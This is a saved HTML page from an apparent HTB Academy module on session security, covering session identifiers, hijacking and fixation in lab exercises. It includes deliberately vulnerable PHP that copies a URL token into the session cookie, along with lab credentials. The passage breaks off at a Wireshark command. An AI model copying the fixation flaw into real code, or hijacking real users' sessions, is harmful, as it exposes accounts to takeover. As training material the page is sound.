@@ -1,0 +1,1059 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>Session Security · HTB Academy Library</title>
+<meta name="description" content="A user session can be defined as a sequence of requests originating from the same client and the associated responses during a specific time period. Modern web applications need to maintain user sessions to keep track…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">Session Security</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>Session Security</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=crest-cct-app-preparation">CREST CCT APP Preparation</a><a class="badge cat-path" href="../../modules/?path=crest-cct-inf-preparation">CREST CCT INF Preparation</a><a class="badge cat-path" href="../../modules/?path=crest-cpsa-crt-preparation">CREST CPSA-CRT Preparation</a></div>
+    <h1>Session Security</h1>
+    <p class="module-summary">A user session can be defined as a sequence of requests originating from the same client and the associated responses during a specific time period. Modern web applications need to maintain user sessions to keep track…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>14 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±54 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>49 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>11.901 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="session-security" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/session-security.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Introduction to Sessions<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>A user session can be defined as a sequence of requests originating from the same client and the associated responses during a specific time period. Modern web applications need to maintain user sessions to keep track of information and status about each user. User sessions facilitate the assignment of access or authorization rights, localization settings, etc., while users interact with an application, pre, and post-authentication.</p>
+<p>HTTP is a stateless communication protocol, and as such, any request-response transaction is unrelated to other transactions. This means that each request should carry all needed information for the server to act upon it appropriately, and the session state resides on the client's side only.</p>
+<p>For the reason above, web applications utilize cookies, URL parameters, URL arguments (on GET requests), body arguments (on POST requests), and other proprietary solutions for session tracking and management purposes.</p>
+<hr>
+<h2 id="section-1-h2-1" class="anchored">Session Identifier Security</h2>
+<p>A unique <strong>session identifier</strong> (Session ID) or token is the basis upon which user sessions are generated and distinguished.</p>
+<p>We should clarify that if an attacker obtains a session identifier, this can result in session hijacking, where the attacker can essentially impersonate the victim in the web application.</p>
+<p>An attacker can obtain a session identifier through a multitude of techniques, not all of which include actively attacking the victim. A session identifier can also be:</p>
+<ul>
+<li>Captured through passive traffic/packet sniffing</li>
+<li>Identified in logs</li>
+<li>Predicted</li>
+<li>Brute Forced</li>
+</ul>
+<p>Now let us focus on session identifier security for a minute.</p>
+<p>A session identifier's security level depends on its:</p>
+<ul>
+<li><code>Validity Scope</code> (a secure session identifier should be valid for one session only)</li>
+<li><code>Randomness</code> (a secure session identifier should be generated through a robust random number/string generation algorithm so that it cannot be predicted)</li>
+<li><code>Validity Time</code> (a secure session identifier should expire after a certain amount of time)</li>
+</ul>
+<p>The established programming technologies (PHP, JSP, etc.) generate session identifiers that "comply" with the above <em>validity scope</em>, <em>randomness</em>, and <em>validity time</em> requirements. If you come across a custom session identifier generation implementation, proceed with extreme caution and be as exhaustive as possible in your tests.</p>
+<p>A session identifier's security level also depends on the location where it is stored:</p>
+<ul>
+<li><code>URL</code>: If this is the case, the HTTP <em>Referer</em> header can leak a session identifier to other websites. In addition, browser history will also contain any session identifier stored in the URL.</li>
+<li><code>HTML</code>:  If this is the case, the session identifier can be identified in both the browser's cache memory and any intermediate proxies</li>
+<li><code>sessionStorage</code>: SessionStorage is a browser storage feature introduced in HTML5. Session identifiers stored in sessionStorage can be retrieved as long as the tab or the browser is open. In other words, sessionStorage data gets cleared when the <em>page session</em> ends. Note that a page session survives over page reloads and restores.</li>
+<li><code>localStorage</code>: LocalStorage is a browser storage feature introduced in HTML5. Session identifiers stored in localStorage can be retrieved as long as localStorage does not get deleted by the user. This is because data stored within localStorage will not be deleted when the browser process is terminated, with the exception of "private browsing" or "incognito" sessions where data stored within localStorage are deleted by the time the last tab is closed.</li>
+</ul>
+<p>Session identifiers that are managed with no server interference or that do not follow the secure "characteristics" above should be reported as weak.</p>
+<hr>
+<h2 id="section-1-h2-2" class="anchored">Session Attacks</h2>
+<p>This module will cover different types of session attacks and how to exploit them. These are:</p>
+<ul>
+<li>
+<p><code>Session Hijacking</code>: In session hijacking attacks, the attacker takes advantage of insecure session identifiers, finds a way to obtain them, and uses them to authenticate to the server and impersonate the victim.</p>
+</li>
+<li>
+<p><code>Session Fixation</code>: Session Fixation occurs when an attacker can fixate a (valid) session identifier. As you can imagine, the attacker will then have to trick the victim into logging into the application using the aforementioned session identifier. If the victim does so, the attacker can proceed to a Session Hijacking attack (since the session identifier is already known).</p>
+</li>
+<li>
+<p><code>XSS (Cross-Site Scripting)</code> &lt;-- With a focus on user sessions</p>
+</li>
+<li>
+<p><code>CSRF (Cross-Site Request Forgery)</code>: Cross-Site Request Forgery (CSRF or XSRF) is an attack that forces an end-user to execute inadvertent actions on a web application in which they are currently authenticated. This attack is usually mounted with the help of attacker-crafted web pages that the victim must visit or interact with. These web pages contain malicious requests that essentially inherit the identity and privileges of the victim to perform an undesired function on the victim's behalf.</p>
+</li>
+<li>
+<p><code>Open Redirects</code> &lt;-- With a focus on user sessions: An Open Redirect vulnerability occurs when an attacker can redirect a victim to an attacker-controlled site by abusing a legitimate application's redirection functionality. In such cases, all the attacker has to do is specify a website under their control in a redirection URL of a legitimate website and pass this URL to the victim. As you can imagine, this is possible when the legitimate application's redirection functionality does not perform any kind of validation regarding the websites which the redirection points to.</p>
+</li>
+</ul>
+<hr>
+<h2 id="section-1-h2-3" class="anchored">Module Targets</h2>
+<p>We will refer to URLs such as <code>http://xss.htb.net</code> throughout the module sections and exercises. We utilize virtual hosts (vhosts) to house the web applications to simulate a large, realistic environment with multiple webservers. Since these vhosts all map to a different directory on the same host, we have to make manual entries in our <code>/etc/hosts</code> file on the Pwnbox or local attack VM to interact with the lab. This needs to be done for any examples that show scans or screenshots using an FQDN.</p>
+<p>To do this quickly, we could run the following (be reminded that the password for your user can be found inside the <code>my_credentials.txt</code> file, which is placed on the Pwnbox's Desktop):</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">IP=ENTER SPAWNED TARGET IP HERE
+printf "%s\t%s\n\n" "$IP" "xss.htb.net csrf.htb.net oredirect.htb.net minilab.htb.net" | sudo tee -a /etc/hosts
+</code></pre></div><p>After this command, our <code>/etc/hosts</code> file would look like the following (on a newly spawned Pwnbox):</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">cat /etc/hosts
+<span class="hljs-meta prompt_">
+# </span><span class="language-bash">Your system has configured <span class="hljs-string">'manage_etc_hosts'</span> as True.</span>
+<span class="hljs-meta prompt_"># </span><span class="language-bash">As a result, <span class="hljs-keyword">if</span> you wish <span class="hljs-keyword">for</span> changes to this file to persist</span>
+<span class="hljs-meta prompt_"># </span><span class="language-bash"><span class="hljs-keyword">then</span> you will need to either</span>
+<span class="hljs-meta prompt_"># </span><span class="language-bash">a.) make changes to the master file <span class="hljs-keyword">in</span> /etc/cloud/templates/hosts.debian.tmpl</span>
+<span class="hljs-meta prompt_"># </span><span class="language-bash">b.) change or remove the value of <span class="hljs-string">'manage_etc_hosts'</span> <span class="hljs-keyword">in</span></span>
+<span class="hljs-meta prompt_"># </span><span class="language-bash">    /etc/cloud/cloud.cfg or cloud-config from user-data</span>
+<span class="hljs-meta prompt_">#</span><span class="language-bash">
+127.0.1.1 htb-9zftpkslke.htb-cloud.com htb-9zftpkslke</span>
+127.0.0.1 localhost
+<span class="hljs-meta prompt_">
+# </span><span class="language-bash">The following lines are desirable <span class="hljs-keyword">for</span> IPv6 capable hosts</span>
+::1 ip6-localhost ip6-loopback
+fe00::0 ip6-localnet
+ff00::0 ip6-mcastprefix
+ff02::1 ip6-allnodes
+ff02::2 ip6-allrouters
+ff02::3 ip6-allhosts
+
+&lt;TARGET IP&gt;	xss.htb.net csrf.htb.net oredirect.htb.net minilab.htb.net
+</code></pre></div><p>You may wish to write your own script or edit the hosts file by hand, which is fine.</p>
+<div class="card bg-light">
+    <div class="card-body">
+				 <p class="mb-0">If you spawn a target during a section and cannot access it directly via the IP be sure to check your hosts file and update any entries!</p>
+    </div>
+</div>
+<p>Module exercises that require vhosts will display a list that you can use to edit your hosts file after spawning the target VM at the bottom of the respective section.</p>
+<p>Let's now dive into each of the previously mentioned session attacks and vulnerabilities in detail.</p>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Session Hijacking<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>In session hijacking attacks, the attacker takes advantage of insecure session identifiers, finds a way to obtain them, and uses them to authenticate to the server and impersonate the victim.</p>
+<p>An attacker can obtain a victim's session identifier using several methods, with the most common being:</p>
+<ul>
+<li>Passive Traffic Sniffing</li>
+<li>Cross-Site Scripting (XSS)</li>
+<li>Browser history or log-diving</li>
+<li>Read access to a database containing session information</li>
+</ul>
+<p>As mentioned in the previous section, if a session identifier's security level is low, an attacker may also be able to brute force it or even predict it.</p>
+<hr>
+<h2 id="section-2-h2-1" class="anchored">Session Hijacking Example</h2>
+<p>Proceed to the end of this section and click on <code>Click here to spawn the target system!</code>. Use the provided Pwnbox or a local VM with the supplied VPN key to reach the target application and follow along. Don't forget to configure the specified vhost (<code>xss.htb.net</code>) to access the application.</p>
+<p>A quick way to specify this (and any other) vhost in your attacking system is the below:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">IP=ENTER SPAWNED TARGET IP HERE
+printf "%s\t%s\n\n" "$IP" "xss.htb.net csrf.htb.net oredirect.htb.net minilab.htb.net" | sudo tee -a /etc/hosts
+</code></pre></div><p><strong>Part 1: Identify the session identifier</strong></p>
+<p>Navigate to <code>http://xss.htb.net</code> and log in to the application using the credentials below:</p>
+<ul>
+<li>Email: heavycat106</li>
+<li>Password: rocknrol</li>
+</ul>
+<p>This is an account that we created to look into the application!</p>
+<p>You should now be logged in as "Julie Rogers."</p>
+<p>Using Web Developer Tools (Shift+Ctrl+I in the case of Firefox), notice that the application is using a cookie named <code>auth-session</code> most probably as a session identifier. Double click this cookie's value and copy it!
+<img class="md-image" src="../../assets/media/d7/d70d1013e27083aa.webp" alt="Browser window showing a profile card for Julie Rogers (@heavycat106) and a developer tools panel with a highlighted auth-session cookie value." width="1313" height="858" loading="lazy" decoding="async" data-full="../../assets/media/d7/d70d1013e27083aa.webp" data-caption="Browser window showing a profile card for Julie Rogers (@heavycat106) and a developer tools panel with a highlighted auth-session cookie value."></p>
+<hr>
+<p><strong>Part 2: Simulate an attacker</strong></p>
+<p>Now, suppose that you are the attacker and you somehow got access to the <code>auth-session</code> cookie's value for the user "Julie Rogers".</p>
+<p>Open a <code>New Private Window</code> and navigate to <code>http://xss.htb.net</code> again. Using Web Developer Tools (Shift+Ctrl+I in the case of Firefox), replace the current <code>auth-session</code> cookie's value with the one you copied in Part 1. Reload the current page, and you will notice that you are logged in as "Julie Rogers" without using any credentials!</p>
+<p><img class="md-image" src="../../assets/media/c9/c9bde22f741fc67c.webp" alt="Two browser windows showing Julie Rogers' profile and developer tools with highlighted auth-session cookie values." width="1375" height="1667" loading="lazy" decoding="async" data-full="../../assets/media/c9/c9bde22f741fc67c.webp" data-caption="Two browser windows showing Julie Rogers' profile and developer tools with highlighted auth-session cookie values."></p>
+<p>Congratulations! You just practiced your first session hijacking attack!</p>
+<p>Please note that you could come across web applications that utilize more than one cookie for session tracking purposes.</p>
+<p>In the following sections, we will cover how you can mount the most common session attacks in detail.</p>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>Session Fixation<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Session Fixation occurs when an attacker can fixate a (valid) session identifier. As you can imagine, the attacker will then have to trick the victim into logging into the application using the aforementioned session identifier. If the victim does so, the attacker can proceed to a Session Hijacking attack (since the session identifier is already known).</p>
+<p>Such bugs usually occur when session identifiers (such as cookies) are being accepted from <em>URL Query Strings</em> or <em>Post Data</em> (more on that in a bit).</p>
+<p>Session Fixation attacks are usually mounted in three stages:</p>
+<p><strong>Stage 1: Attacker manages to obtain a valid session identifier</strong></p>
+<p>Authenticating to an application is not always a requirement to get a valid session identifier, and a large number of applications assign valid session identifiers to anyone who browses them. This also means that an attacker can be assigned a valid session identifier without having to authenticate.</p>
+<p><strong>Note</strong>: An attacker can also obtain a valid session identifier by creating an account on the targeted application (if this is a possibility).</p>
+<p><strong>Stage 2: Attacker manages to fixate a valid session identifier</strong></p>
+<p>The above is expected behavior, but it can turn into a session fixation vulnerability if:</p>
+<ul>
+<li>The assigned session identifier pre-login remains the same post-login <code>and</code></li>
+<li>Session identifiers (such as cookies) are being accepted from <em>URL Query Strings</em> or <em>Post Data</em> and propagated to the application</li>
+</ul>
+<p>If, for example, a session-related parameter is included in the URL (and not on the cookie header) and any specified value eventually becomes a session identifier, then the attacker can fixate a session.</p>
+<p><strong>Stage 3: Attacker tricks the victim into establishing a session using the abovementioned session identifier</strong></p>
+<p>All the attacker has to do is craft a URL and lure the victim into visiting it. If the victim does so, the web application will then assign this session identifier to the victim.</p>
+<p>The attacker can then proceed to a session hijacking attack since the session identifier is already known.</p>
+<hr>
+<h2 id="section-3-h2-1" class="anchored">Session Fixation Example</h2>
+<p>Proceed to the end of this section and click on <code>Click here to spawn the target system!</code> or the <code>Reset Target</code> icon. Use the provided Pwnbox or a local VM with the supplied VPN key to reach the target application and follow along. Don't forget to configure the specified vhost (<code>oredirect.htb.net</code>) to access the application.</p>
+<p><strong>Part 1: Session fixation identification</strong></p>
+<p>Navigate to <code>oredirect.htb.net</code>. You will come across a URL of the below format:</p>
+<p><code>http://oredirect.htb.net/?redirect_uri=/complete.html&amp;token=&lt;RANDOM TOKEN VALUE&gt;</code></p>
+<p>Using Web Developer Tools (Shift+Ctrl+I in the case of Firefox), notice that the application uses a session cookie named <code>PHPSESSID</code> and that the cookie's value is the same as the <code>token</code> parameter's value on the URL.</p>
+<p><img class="md-image" src="../../assets/media/8e/8eae8e61caa8e943.webp" alt="Browser window showing a URL with a highlighted token and developer tools panel displaying a PHPSESSID cookie value." width="1600" height="1622" loading="lazy" decoding="async" data-full="../../assets/media/8e/8eae8e61caa8e943.webp" data-caption="Browser window showing a URL with a highlighted token and developer tools panel displaying a PHPSESSID cookie value."></p>
+<p>If any value or a valid session identifier specified in the <code>token</code> parameter on the URL is propagated to the <code>PHPSESSID</code> cookie's value, we are probably dealing with a session fixation vulnerability.</p>
+<p>Let us see if that is the case, as follows.</p>
+<p><strong>Part 2: Session fixation exploitation attempt</strong></p>
+<p>Open a <code>New Private Window</code> and navigate to <code>http://oredirect.htb.net/?redirect_uri=/complete.html&amp;token=IControlThisCookie</code></p>
+<p>Using Web Developer Tools (Shift+Ctrl+I in the case of Firefox), notice that the <code>PHPSESSID</code> cookie's value is <code>IControlThisCookie</code></p>
+<p><img class="md-image" src="../../assets/media/35/35d94b877e2f74c0.webp" alt="Browser window showing a URL with a highlighted token 'ControlThisCookie' and developer tools panel displaying a PHPSESSID cookie value." width="1600" height="1695" loading="lazy" decoding="async" data-full="../../assets/media/35/35d94b877e2f74c0.webp" data-caption="Browser window showing a URL with a highlighted token 'ControlThisCookie' and developer tools panel displaying a PHPSESSID cookie value."></p>
+<p>We are dealing with a Session Fixation vulnerability. An attacker could send a URL similar to the above to a victim. If the victim logs into the application, the attacker could easily hijack their session since the session identifier is already known (the attacker fixated it).</p>
+<p><strong>Note</strong>: Another way of identifying this is via blindly putting the session identifier name and value in the URL and then refreshing.</p>
+<p>For example, suppose we are looking into <code>http://insecure.exampleapp.com/login</code> for session fixation bugs, and the session identifier being used is a cookie named <code>PHPSESSID</code>. To test for session fixation, we could try the following <code>http://insecure.exampleapp.com/login?PHPSESSID=AttackerSpecifiedCookieValue</code> and see if the specified cookie value is propagated to the application (as we did in this section's lab exercise).</p>
+<p>Below is the vulnerable code of this section's lab exercise.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+    <span class="hljs-keyword">if</span> (!<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">"token"</span>])) {
+        <span class="hljs-title function_ invoke__">session_start</span>();
+        <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: /?redirect_uri=/complete.html&amp;token="</span> . <span class="hljs-title function_ invoke__">session_id</span>());
+    } <span class="hljs-keyword">else</span> {
+        <span class="hljs-title function_ invoke__">setcookie</span>(<span class="hljs-string">"PHPSESSID"</span>, <span class="hljs-variable">$_GET</span>[<span class="hljs-string">"token"</span>]);
+    }
+<span class="hljs-meta">?&gt;</span>
+</code></pre></div><p>Let us break the above piece of code down.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">if</span> (!<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">"token"</span>])) {
+     <span class="hljs-title function_ invoke__">session_start</span>();
+</code></pre></div><p>The above piece of code can be translated as follows: If the <em>token</em> parameter hasn't been defined, start a session (generate and provide a valid session identifier).</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: /?redirect_uri=/complete.html&amp;token="</span> . <span class="hljs-title function_ invoke__">session_id</span>());
+</code></pre></div><p>The above piece of code can be translated as follows: Redirect the user to <code>/?redirect_uri=/complete.html&amp;token=</code> and then call the <em>session_id()</em> function to append <em>session_id</em> onto the token value.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"> } <span class="hljs-keyword">else</span> {
+        <span class="hljs-title function_ invoke__">setcookie</span>(<span class="hljs-string">"PHPSESSID"</span>, <span class="hljs-variable">$_GET</span>[<span class="hljs-string">"token"</span>]);
+    }
+</code></pre></div><p>The above piece of code can be translated as follows: If the <em>token</em> parameter is already set (else statement), set <em>PHPSESSID</em> to the value of the <em>token</em> parameter. Any URL in the following format <code>http://oredirect.htb.net/?redirect_uri=/complete.html&amp;token=AttackerSpecifiedCookieValue</code> will update <em>PHPSESSID</em>'s value with the <em>token</em> parameter's value.</p>
+<p>By now, we have covered session hijacking and session fixation. Moving forward, let us see some ways through which a bug bounty hunter or penetration tester can obtain valid session identifiers that can be then used to hijack a user's session.</p>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>Obtaining Session Identifiers without User Interaction<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>There are multiple attacking techniques through which a bug bounty hunter or penetration tester can obtain session identifiers. These attacking techniques can be split into two categories:</p>
+<ol>
+<li>Session ID-obtaining attacks without user interaction</li>
+<li>Session ID-obtaining attacks requiring user interaction</li>
+</ol>
+<p>This section will focus on Session ID-obtaining attacks that do not require user interaction.</p>
+<hr>
+<h2 id="section-4-h2-1" class="anchored">Obtaining Session Identifiers via Traffic Sniffing</h2>
+<p>Traffic sniffing is something that most penetration testers do when assessing a network's security from the inside. You will usually see them plugging their laptops or Raspberry Pis into available ethernet sockets. Doing so allows them to monitor the traffic and gives them an idea of the traffic going through the network (segment) and the services they may attack. Traffic sniffing requires the attacker and the victim to be on the same local network. Then and only then can HTTP traffic be inspected by the attacker. It is impossible for an attacker to perform traffic sniffing remotely.</p>
+<p>You may have noticed that we mentioned HTTP traffic. This is because HTTP is a protocol that transfers data unencrypted. Thus if an attacker is monitoring the network, they can catch all kinds of information such as usernames, passwords, and even session identifiers. This type of information will be more challenging and, most of the time, impossible to obtain if HTTP traffic is encrypted through SSL or IPsec.</p>
+<p>To sum up, obtaining session identifiers through traffic sniffing requires:</p>
+<ul>
+<li>The attacker must be positioned on the same local network as the victim</li>
+<li>Unencrypted HTTP traffic</li>
+</ul>
+<p>There are numerous packet sniffing tools. In this module, we will use <a href="https://www.wireshark.org/" target="_blank" rel="noopener noreferrer">Wireshark</a>. Wireshark has an inbuilt filter function that allows users to filter traffic for a specific protocol such as HTTP, SSH, FTP, and even for a particular source IP address.</p>
+<p>Let us practice session hijacking via traffic sniffing against a web application. This web application is the target we can spawn on the exercise at the end of this section.</p>
+<p>Navigate to the end of this section and click on <code>Click here to spawn the target system!</code> or the <code>Reset Target</code> icon. Use the provided Pwnbox or a local VM with the supplied VPN key to reach the target application and follow along. Don't forget to configure the specified vhost (<code>xss.htb.net</code>) to access the application.</p>
+<p>A quick way to specify this (and any other) vhost in your attacking system is the below:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">IP=ENTER SPAWNED TARGET IP HERE
+printf "%s\t%s\n\n" "$IP" "xss.htb.net csrf.htb.net oredirect.htb.net minilab.htb.net" | sudo tee -a /etc/hosts
+</code></pre></div><p><strong>Part 1: Simulate the attacker</strong></p>
+<p>Navigate to <code>http://xss.htb.net</code> and, using Web Developer Tools (Shift+Ctrl+I in the case of Firefox), notice that the application uses a cookie named <code>auth-session</code> most probably as a session identifier.
+<img class="md-image" src="../../assets/media/49/4928143cafd37f1d.webp" alt="Browser window showing login fields for email 'coolguy123' and password, with developer tools panel displaying an auth-session cookie value." width="1600" height="1043" loading="lazy" decoding="async" data-full="../../assets/media/49/4928143cafd37f1d.webp" data-caption="Browser window showing login fields for email 'coolguy123' and password, with developer tools panel displaying an auth-session cookie value."></p>
+<p>Now fire up Wireshark to start sniffing traffic on the local network as follows.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo -E wireshark
